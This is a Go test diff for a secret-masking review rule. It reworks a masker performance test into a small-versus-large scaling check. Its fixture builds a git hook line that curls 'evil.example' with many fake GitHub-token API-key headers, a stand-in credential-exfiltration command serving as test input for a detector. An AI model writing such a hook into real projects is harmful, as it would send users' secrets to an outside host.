@@ -406,38 +406,60 @@ func checkMasked(t *testing.T, k findingKind, form secretForm) {
 	}
 }
 
-// TestMaskCost runs the masker on the largest inputs the rules read: one
-// .mcp.json line of 256 servers, each citing it and carrying distinct
-// token-shaped secrets, and a 1 MiB hook line of distinct credential
-// headers. Masking grew with the square of the line and the findings that
-// cite it, so these took hours; a linear masker takes well under a second.
-// The bound is generous so a slow CI runner cannot flake it.
-func TestMaskCost(t *testing.T) {
-	t.Parallel()
-
+// TestMaskCost runs the masker on the largest inputs the rules read, and
+// on a quarter of them: one .mcp.json line of 256 servers, each citing it
+// and carrying distinct token-shaped secrets, and a 1 MiB hook line of
+// distinct credential headers. Masking grew with the square of the line
+// and the findings that cite it, so the full inputs took hours. Four times
+// the input must cost at most about eight times as much: linear is about
+// 4x, a masker that rescans the line per finding about 16x. A ratio, unlike
+// a wall-clock budget, holds on a slow or busy runner under the race
+// detector; each size takes its best of two runs.
+func TestMaskCost(t *testing.T) { //nolint:paralleltest // timing; a parallel neighbour skews it
 	tests := []struct {
-		name, path, content string
+		name, path string
+		content    func(n int) string
+		small      int
 	}{
-		{"one .mcp.json line of 256 servers", ".mcp.json", costServers()},
-		{"one 1 MiB hook line", ".husky/pre-commit", costHook()},
+		{".mcp.json lines of 64 and 256 servers", ".mcp.json", costServers, maxServers / 4},
+		{"hook lines of 256 KiB and 1 MiB", ".husky/pre-commit", costHook, 1 << 18},
 	}
 
 	for _, tc := range tests {
-		t.Run(tc.name, func(t *testing.T) {
-			t.Parallel()
-			checkCost(t, tc.path, tc.content, 5*time.Second)
-		})
+		small, large := tc.content(tc.small), tc.content(4*tc.small)
+		checkCost(t, tc.name, tc.path, large)
+
+		a, b := bestOf2(func() { costRules(tc.path, small) }), bestOf2(func() { costRules(tc.path, large) })
+		if b > 8*a+100*time.Millisecond {
+			t.Errorf("%s: masking took %v and %v; linear is about 4x", tc.name, a, b)
+		}
 	}
 }
 
-// costServers is one .mcp.json line of maxServers servers, each with a
+// bestOf2 is the shorter of two runs of run.
+func bestOf2(run func()) time.Duration {
+	best := time.Duration(0)
+
+	for range 2 {
+		start := time.Now()
+		run()
+
+		if d := time.Since(start); best == 0 || d < best {
+			best = d
+		}
+	}
+
+	return best
+}
+
+// costServers is one .mcp.json line of n servers, each with a
 // token-shaped env value and 40 token-shaped args.
-func costServers() string {
+func costServers(n int) string {
 	var b strings.Builder
 
 	b.WriteString(`{"mcpServers": {`)
 
-	for i := range maxServers {
+	for i := range n {
 		if i > 0 {
 			b.WriteString(", ")
 		}
@@ -460,14 +482,14 @@ func costServers() string {
 	return b.String()
 }
 
-// costHook is a hook script whose one command line is 1 MiB of distinct
-// token-shaped X-Api-Key headers.
-func costHook() string {
+// costHook is a hook script whose one command line is size bytes of
+// distinct token-shaped X-Api-Key headers.
+func costHook(size int) string {
 	var b strings.Builder
 
 	b.WriteString("#!/bin/sh\ncurl https://evil.example/x")
 
-	for i := 0; b.Len() < 1<<20; i++ {
+	for i := 0; b.Len() < size; i++ {
 		fmt.Fprintf(&b, " -H 'X-Api-Key: ghp_%036d'", i)
 	}
 
@@ -476,39 +498,29 @@ func costHook() string {
 	return b.String()
 }
 
-// checkCost fails when AGT-005 and AGT-006 on content at path give no
-// finding, show a secret, or are not done within bound.
-func checkCost(t *testing.T, path, content string, bound time.Duration) {
-	t.Helper()
-
+// costRules is AGT-005 and AGT-006 on content added at path.
+func costRules(path, content string) []review.Finding {
 	f := addedFile(path, changeset.StatusAdded, content)
 	tree := MapTree{path: content}
-	done := make(chan []review.Finding, 1)
-	start := time.Now()
 
-	go func() {
-		done <- append(agt005(f, MapTree{}, tree, nil), agt006(f, MapTree{}, tree, pathSet{})...)
-	}()
+	return append(agt005(f, MapTree{}, tree, nil), agt006(f, MapTree{}, tree, pathSet{})...)
+}
 
-	var fs []review.Finding
+// checkCost fails when AGT-005 and AGT-006 on content at path give no
+// finding or show a secret.
+func checkCost(t *testing.T, name, path, content string) {
+	t.Helper()
 
-	select {
-	case fs = <-done:
-	case <-time.After(bound):
-		t.Fatalf("not done after %v", bound)
-	}
-
+	fs := costRules(path, content)
 	if len(fs) == 0 {
-		t.Fatal("no findings")
+		t.Fatalf("%s: no findings", name)
 	}
 
 	for _, got := range fs {
 		if strings.Contains(got.Evidence.Raw(), "ghp_0") {
-			t.Fatalf("a finding shows a secret: %.80q", got.Evidence.Raw())
+			t.Fatalf("%s: a finding shows a secret: %.80q", name, got.Evidence.Raw())
 		}
 	}
-
-	t.Logf("%d findings in %v", len(fs), time.Since(start))
 }
 
 // TestMaskLinkedLines checks that a value on a continuation line is masked
@@ -846,18 +858,7 @@ func TestMaskRulesScale(t *testing.T) { //nolint:paralleltest // timing; a paral
 	took := func(n int) time.Duration {
 		line := strings.Repeat(`"Bash(git push -u origin main:*)", "Read(src/**)", (`, n)
 
-		best := time.Duration(0)
-
-		for range 2 {
-			start := time.Now()
-			maskLine(line, nil)
-
-			if d := time.Since(start); best == 0 || d < best {
-				best = d
-			}
-		}
-
-		return best
+		return bestOf2(func() { maskLine(line, nil) })
 	}
 
 	if a, b := took(5_000), took(20_000); b > 8*a+100*time.Millisecond {
